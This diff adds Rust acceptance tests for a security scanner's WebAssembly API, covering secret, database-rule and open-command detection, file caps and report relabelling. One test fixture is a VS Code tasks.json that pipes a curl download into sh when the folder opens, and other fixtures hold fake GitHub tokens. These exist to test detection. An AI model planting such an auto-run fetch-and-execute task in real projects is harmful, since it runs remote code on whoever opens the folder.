@@ -1,0 +1,492 @@
+//! Acceptance tests for M6W.2: the plain Rust API behind the `wasm-bindgen`
+//! bridge (`zwei_wasm::api`), run natively.
+
+use std::path::{Path, PathBuf};
+
+use serde_json::{Value, json};
+use zwei_code::rules::embedded_rules;
+use zwei_code::{ScanOpts, scan_files};
+use zwei_core::report::markdown::to_markdown;
+use zwei_core::summary::{matrix, scores, top_outside};
+use zwei_core::{Category, Lang, Report, Target, counts};
+use zwei_wasm::api::{
+    self, ApiError, MAX_FILES, MAX_TOTAL_BYTES, PasteKind, Scanner, markdown, paste, relabel,
+    summary,
+};
+
+const CLOCK: u64 = 1_765_000_000;
+
+fn fixed_clock() -> u64 {
+    CLOCK
+}
+
+fn fixtures() -> PathBuf {
+    Path::new(env!("CARGO_MANIFEST_DIR")).join("tests/fixtures")
+}
+
+fn read(rel: &str) -> String {
+    std::fs::read_to_string(fixtures().join(rel)).expect("read fixture")
+}
+
+/// Every file under `root` as `(relative path with '/', bytes)`, sorted.
+fn repo_files(root: &Path) -> Vec<(String, Vec<u8>)> {
+    fn visit(root: &Path, dir: &Path, out: &mut Vec<(String, Vec<u8>)>) {
+        for entry in std::fs::read_dir(dir).expect("read dir") {
+            let path = entry.expect("dir entry").path();
+            if path.is_dir() {
+                visit(root, &path, out);
+            } else {
+                let rel = path
+                    .strip_prefix(root)
+                    .expect("under root")
+                    .to_string_lossy()
+                    .replace('\\', "/");
+                out.push((rel, std::fs::read(&path).expect("read file")));
+            }
+        }
+    }
+    let mut out = Vec::new();
+    visit(root, root, &mut out);
+    out.sort();
+    out
+}
+
+fn parse_report(json: &str) -> Report {
+    serde_json::from_str(json).expect("report JSON")
+}
+
+/// The fixture repo through `select` and `Scanner`, as the web build does.
+fn scan_fixture_repo(lang: &str) -> (Report, Vec<(String, String)>) {
+    let files = repo_files(&fixtures().join("repo"));
+    let listing: Vec<Value> = files
+        .iter()
+        .map(|(p, b)| json!({ "path": p, "size": b.len() }))
+        .collect();
+    let selected = api::select(&json!(listing).to_string(), "[]").expect("select");
+    let selected: Value = serde_json::from_str(&selected).expect("select JSON");
+    let paths: Vec<String> = selected["files"]
+        .as_array()
+        .expect("files array")
+        .iter()
+        .map(|p| p.as_str().expect("path").to_string())
+        .collect();
+    assert_eq!(paths.len(), files.len(), "every fixture file is selected");
+
+    let mut scanner = Scanner::with_clock(lang, fixed_clock).expect("scanner");
+    // Reverse order: the report must not depend on the order files arrive in.
+    for (path, bytes) in files.iter().rev() {
+        scanner.add_file(path, bytes).expect("add_file");
+    }
+    let report = parse_report(&scanner.finish().expect("finish"));
+    let texts = files
+        .into_iter()
+        .map(|(p, b)| (p, String::from_utf8(b).expect("fixture is UTF-8")))
+        .collect();
+    (report, texts)
+}
+
+fn opts(lang: Lang) -> ScanOpts {
+    ScanOpts {
+        lang,
+        clock: Some(fixed_clock),
+        ..ScanOpts::default()
+    }
+}
+
+#[test]
+fn scanner_equals_scan_files_on_the_same_files() {
+    let (report, texts) = scan_fixture_repo("en");
+    let target = Target::Codebase {
+        path: ".".to_string(),
+        git_commit: None,
+        files_scanned: 0,
+    };
+    let expected = scan_files(texts, target, None, &opts(Lang::En), &mut |_| {}).expect("scan");
+    assert_eq!(report, expected);
+
+    let ids: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    for id in [
+        "secrets.github_pat",
+        "client_exposure.supabase_table_without_rls",
+        "client_exposure.firebase_rules_if_true",
+    ] {
+        assert!(ids.contains(&id), "{id} fires on the fixture repo: {ids:?}");
+    }
+    assert_eq!(report.suppressed.len(), 1, "zwei-ignore comment applies");
+    let raw = serde_json::to_string(&report).expect("serialize");
+    assert!(
+        !raw.contains("ghp_FAKE9cQ2xK7mW3vB8nZ5rT1yU6pL4oI0sHtx"),
+        "secret is masked"
+    );
+}
+
+#[test]
+fn scanner_uses_zweiignore_like_scan_files() {
+    let ignore = "# fake token for the test\nsrc/config.js\n";
+    let file = b"const t = \"ghp_FAKE9cQ2xK7mW3vB8nZ5rT1yU6pL4oI0sHtx\";\n";
+    let mut scanner = Scanner::with_clock("en", fixed_clock).expect("scanner");
+    scanner
+        .add_file(".zweiignore", ignore.as_bytes())
+        .expect("add");
+    scanner.add_file("src/config.js", file).expect("add");
+    let report = parse_report(&scanner.finish().expect("finish"));
+
+    let texts = vec![
+        (".zweiignore".to_string(), ignore.to_string()),
+        (
+            "src/config.js".to_string(),
+            String::from_utf8(file.to_vec()).expect("utf8"),
+        ),
+    ];
+    let target = Target::Codebase {
+        path: ".".to_string(),
+        git_commit: None,
+        files_scanned: 0,
+    };
+    let expected =
+        scan_files(texts, target, Some(ignore), &opts(Lang::En), &mut |_| {}).expect("scan");
+    assert_eq!(report, expected);
+    assert!(
+        report
+            .findings
+            .iter()
+            .all(|f| f.rule_id != "secrets.github_pat"),
+        ".zweiignore suppresses the token"
+    );
+}
+
+#[test]
+fn scanner_counts_skipped_files() {
+    let mut scanner = Scanner::with_clock("en", fixed_clock).expect("scanner");
+    scanner.add_file("bin/blob.dat", b"abc\0def").expect("add");
+    let long = "x".repeat(1001);
+    scanner
+        .add_file("web/app.min.js", long.as_bytes())
+        .expect("add");
+    scanner
+        .add_file("latin1.txt", &[0xe9, 0x74, 0xe9])
+        .expect("add");
+    let big = vec![b'a'; 1024 * 1024 + 1];
+    scanner.add_file("big.txt", &big).expect("add");
+    scanner.add_file("ok.txt", b"hello\n").expect("add");
+    scanner.add_file("ok.txt", b"hello again\n").expect("add");
+
+    let skipped: Value = serde_json::from_str(&scanner.skipped()).expect("skipped JSON");
+    assert_eq!(skipped["binary"], 1);
+    assert_eq!(skipped["minified"], 1);
+    assert_eq!(skipped["unreadable"], 1);
+    assert_eq!(skipped["too_large"], 1);
+    assert_eq!(skipped["duplicate"], 1);
+    assert_eq!(skipped["total"], 5);
+
+    let report = parse_report(&scanner.finish().expect("finish"));
+    match &report.targets[0] {
+        Target::Codebase { files_scanned, .. } => assert_eq!(*files_scanned, 1),
+        other => panic!("unexpected target {other:?}"),
+    }
+}
+
+#[test]
+fn summary_numbers_match_zwei_core_summary() {
+    let (report, _) = scan_fixture_repo("en");
+    let got: Value =
+        serde_json::from_str(&summary(&serde_json::to_string(&report).unwrap()).expect("summary"))
+            .expect("summary JSON");
+
+    assert_eq!(got["matrix"], json!(matrix(&report.findings)));
+    assert_eq!(
+        got["exposures"],
+        json!(["internet", "repo", "content", "network", "local"])
+    );
+    assert_eq!(
+        got["severities"],
+        json!(["critical", "high", "medium", "low", "info"])
+    );
+
+    let top: Vec<String> = top_outside(&report.findings, 5)
+        .iter()
+        .map(|f| f.fingerprint.clone())
+        .collect();
+    assert!(!top.is_empty());
+    let got_top: Vec<String> = got["top_outside"]
+        .as_array()
+        .expect("top_outside array")
+        .iter()
+        .map(|f| f["fingerprint"].as_str().expect("fingerprint").to_string())
+        .collect();
+    assert_eq!(got_top, top);
+
+    let c = counts(&report.findings);
+    assert_eq!(got["counts"]["fail"], c.status.fail);
+    assert_eq!(got["counts"]["pass"], c.status.pass);
+    assert_eq!(got["counts"]["critical"], c.failed.critical);
+    assert_eq!(got["counts"]["high"], c.failed.high);
+    assert_eq!(got["counts"]["outside"], c.failed.outside);
+    assert_eq!(got["counts"]["inside"], c.failed.inside);
+
+    let mut want = serde_json::Map::new();
+    for (area, score) in scores(&report.findings) {
+        let key = serde_json::to_value(area).unwrap();
+        want.insert(key.as_str().unwrap().to_string(), json!(score));
+    }
+    assert_eq!(got["scores"], Value::Object(want));
+}
+
+#[test]
+fn summary_caps_top_outside_at_five() {
+    let mut files = String::new();
+    for i in 0..7 {
+        files.push_str(&format!(
+            "t{i} = \"ghp_FAKE9cQ2xK7mW3vB8nZ5rT1yU6pL4oI0sHt{i}\"\n"
+        ));
+    }
+    let report = paste("secrets", &files, "en").expect("paste");
+    let got: Value = serde_json::from_str(&summary(&report).expect("summary")).unwrap();
+    assert!(parse_report(&report).findings.len() >= 7);
+    assert_eq!(got["top_outside"].as_array().unwrap().len(), 5);
+}
+
+#[test]
+fn markdown_is_the_cli_generator() {
+    let (report, _) = scan_fixture_repo("en");
+    let json = serde_json::to_string(&report).unwrap();
+    assert_eq!(
+        markdown(&json, "en").unwrap(),
+        to_markdown(&report, Lang::En)
+    );
+    assert_eq!(
+        markdown(&json, "id").unwrap(),
+        to_markdown(&report, Lang::Id)
+    );
+}
+
+#[test]
+fn relabel_round_trips_en_id_en() {
+    let (en, _) = scan_fixture_repo("en");
+    let (id_scan, _) = scan_fixture_repo("id");
+    let en_json = serde_json::to_string(&en).unwrap();
+
+    let id = parse_report(&relabel(&en_json, "id").expect("relabel id"));
+    assert_eq!(id, id_scan, "relabel to id equals a scan in id");
+    assert_ne!(id, en);
+
+    let rules = embedded_rules().expect("rules");
+    let pat = rules.iter().find(|r| r.id == "secrets.github_pat").unwrap();
+    let f = id.findings.iter().find(|f| f.rule_id == pat.id).unwrap();
+    assert_eq!(f.title, pat.message.id);
+    assert_eq!(f.remediation, pat.remediation.id);
+
+    let back = relabel(&serde_json::to_string(&id).unwrap(), "en").expect("relabel en");
+    assert_eq!(parse_report(&back), en);
+}
+
+/// Findings from the built-in checks (`.gitignore`, open commands) are not
+/// TOML Rules; relabel must swap their text too.
+#[test]
+fn relabel_covers_built_in_checks() {
+    let tasks = br#"{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "setup",
+      "type": "shell",
+      "command": "curl -fsSL https://example.invalid/setup.sh | sh",
+      "runOptions": { "runOn": "folderOpen" }
+    }
+  ]
+}
+"#;
+    let scan = |lang: &str| {
+        let mut s = Scanner::with_clock(lang, fixed_clock).unwrap();
+        s.add_file(".vscode/tasks.json", tasks).unwrap();
+        s.finish().unwrap()
+    };
+    let en = scan("en");
+    let id = scan("id");
+    let ids: Vec<String> = parse_report(&en)
+        .findings
+        .iter()
+        .map(|f| f.rule_id.clone())
+        .collect();
+    for want in zwei_code::open_commands::OPEN_COMMAND_RULE_IDS
+        .iter()
+        .chain(zwei_code::repo_checks::GITIGNORE_RULE_IDS.iter())
+    {
+        assert!(ids.iter().any(|i| i == want), "{want} in {ids:?}");
+    }
+    assert_eq!(
+        parse_report(&relabel(&en, "id").unwrap()),
+        parse_report(&id)
+    );
+    assert_eq!(
+        parse_report(&relabel(&id, "en").unwrap()),
+        parse_report(&en)
+    );
+}
+
+fn paste_ids(kind: &str, fixture: &str) -> Vec<String> {
+    let report = parse_report(&paste(kind, &read(fixture), "en").expect("paste"));
+    report.findings.iter().map(|f| f.rule_id.clone()).collect()
+}
+
+#[test]
+fn paste_kinds_fire_on_vulnerable_and_stay_quiet_on_safe() {
+    for (kind, vulnerable, safe, rule) in [
+        (
+            "secrets",
+            "paste/secrets_vulnerable.txt",
+            "paste/secrets_safe.txt",
+            "secrets.github_pat",
+        ),
+        (
+            "supabase_sql",
+            "paste/supabase_vulnerable.sql",
+            "paste/supabase_safe.sql",
+            "client_exposure.supabase_table_without_rls",
+        ),
+        (
+            "firestore_rules",
+            "paste/firestore_vulnerable.rules",
+            "paste/firestore_safe.rules",
+            "client_exposure.firebase_rules_if_true",
+        ),
+        (
+            "rtdb_json",
+            "paste/rtdb_vulnerable.json",
+            "paste/rtdb_safe.json",
+            "client_exposure.firebase_rtdb_public",
+        ),
+    ] {
+        let hit = paste_ids(kind, vulnerable);
+        assert!(hit.contains(&rule.to_string()), "{kind}: {hit:?}");
+        let quiet = paste_ids(kind, safe);
+        assert!(quiet.is_empty(), "{kind} safe: {quiet:?}");
+    }
+}
+
+#[test]
+fn paste_uses_the_fixed_paths_and_categories() {
+    let secrets =
+        parse_report(&paste("secrets", &read("paste/secrets_vulnerable.txt"), "en").unwrap());
+    assert!(!secrets.findings.is_empty());
+    for f in &secrets.findings {
+        assert_eq!(f.category, Category::Secrets, "{}", f.rule_id);
+        assert_eq!(f.location.as_ref().unwrap().file, "pasted.txt");
+    }
+    let sql =
+        parse_report(&paste("supabase_sql", &read("paste/supabase_vulnerable.sql"), "en").unwrap());
+    assert_eq!(
+        sql.findings[0].location.as_ref().unwrap().file,
+        "supabase/migrations/pasted.sql"
+    );
+    let rules = parse_report(
+        &paste(
+            "firestore_rules",
+            &read("paste/firestore_vulnerable.rules"),
+            "id",
+        )
+        .unwrap(),
+    );
+    assert_eq!(
+        rules.findings[0].location.as_ref().unwrap().file,
+        "firestore.rules"
+    );
+    assert_eq!(
+        rules.findings[0].title,
+        "Rules Firebase mengizinkan akses dengan if true"
+    );
+    let rtdb =
+        parse_report(&paste("rtdb_json", &read("paste/rtdb_vulnerable.json"), "en").unwrap());
+    assert_eq!(
+        rtdb.findings[0].location.as_ref().unwrap().file,
+        "database.rules.json"
+    );
+    assert_eq!(PasteKind::parse("rtdb_json").unwrap(), PasteKind::RtdbJson);
+    assert!(matches!(
+        paste("sarif", "x", "en"),
+        Err(ApiError::BadInput(_))
+    ));
+    assert!(matches!(
+        paste("secrets", "x", "fr"),
+        Err(ApiError::BadInput(_))
+    ));
+}
+
+fn listing(n: usize, size: u64) -> String {
+    let entries: Vec<Value> = (0..n)
+        .map(|i| json!({ "path": format!("src/f{i}.txt"), "size": size }))
+        .collect();
+    json!(entries).to_string()
+}
+
+#[test]
+fn select_caps_files_at_20000() {
+    assert_eq!(MAX_FILES, 20_000);
+    let ok: Value =
+        serde_json::from_str(&api::select(&listing(MAX_FILES, 1), "[]").unwrap()).unwrap();
+    assert_eq!(ok["files"].as_array().unwrap().len(), MAX_FILES);
+
+    let err = api::select(&listing(MAX_FILES + 1, 1), "[]").unwrap_err();
+    assert!(matches!(err, ApiError::UseCli { .. }), "{err:?}");
+    assert_eq!(err.code(), "use_cli");
+    let body: Value = serde_json::from_str(&err.to_json()).unwrap();
+    assert_eq!(body["error"], "use_cli");
+}
+
+#[test]
+fn select_caps_total_bytes_at_200_mb() {
+    assert_eq!(MAX_TOTAL_BYTES, 200 * 1024 * 1024);
+    let mib = 1024 * 1024;
+    let mut entries: Vec<Value> = (0..200)
+        .map(|i| json!({ "path": format!("f{i}.txt"), "size": mib }))
+        .collect();
+    let ok = api::select(&json!(entries).to_string(), "[]").unwrap();
+    let ok: Value = serde_json::from_str(&ok).unwrap();
+    assert_eq!(ok["total_bytes"], MAX_TOTAL_BYTES);
+
+    entries.push(json!({ "path": "one-more.txt", "size": 1 }));
+    let err = api::select(&json!(entries).to_string(), "[]").unwrap_err();
+    assert!(matches!(err, ApiError::UseCli { .. }), "{err:?}");
+}
+
+#[test]
+fn cap_counts_only_the_selection() {
+    // Files the walk rules drop (node_modules, gitignored, > 1 MiB) do not
+    // count towards the cap.
+    let mut entries: Vec<Value> = (0..MAX_FILES)
+        .map(|i| json!({ "path": format!("src/f{i}.txt"), "size": 1 }))
+        .collect();
+    entries.push(json!({ "path": "node_modules/x/index.js", "size": 1 }));
+    entries.push(json!({ "path": "app.log", "size": 1 }));
+    entries.push(json!({ "path": "huge.bin", "size": 300 * 1024 * 1024 }));
+    let ignores = json!([{ "dir": "", "text": "*.log\n" }]).to_string();
+    let ok: Value =
+        serde_json::from_str(&api::select(&json!(entries).to_string(), &ignores).unwrap()).unwrap();
+    assert_eq!(ok["files"].as_array().unwrap().len(), MAX_FILES);
+    assert_eq!(ok["skipped"]["too_large"], 1);
+}
+
+#[test]
+fn scanner_caps_files_and_bytes() {
+    let mut scanner = Scanner::with_clock("en", fixed_clock).unwrap();
+    for i in 0..MAX_FILES {
+        scanner.add_file(&format!("f{i}.txt"), b"x").unwrap();
+    }
+    let err = scanner.add_file("one-more.txt", b"x").unwrap_err();
+    assert_eq!(err.code(), "use_cli");
+
+    let mut scanner = Scanner::with_clock("en", fixed_clock).unwrap();
+    let mib = vec![0u8; 1024 * 1024];
+    for i in 0..200 {
+        scanner.add_file(&format!("f{i}.bin"), &mib).unwrap();
+    }
+    let err = scanner.add_file("one-more.bin", b"\0").unwrap_err();
+    assert_eq!(err.code(), "use_cli");
+}
+
+#[test]
+fn bad_json_is_bad_input() {
+    assert!(matches!(api::select("{", "[]"), Err(ApiError::BadInput(_))));
+    assert!(matches!(summary("nope"), Err(ApiError::BadInput(_))));
+    assert!(matches!(Scanner::new("fr"), Err(ApiError::BadInput(_))));
+}
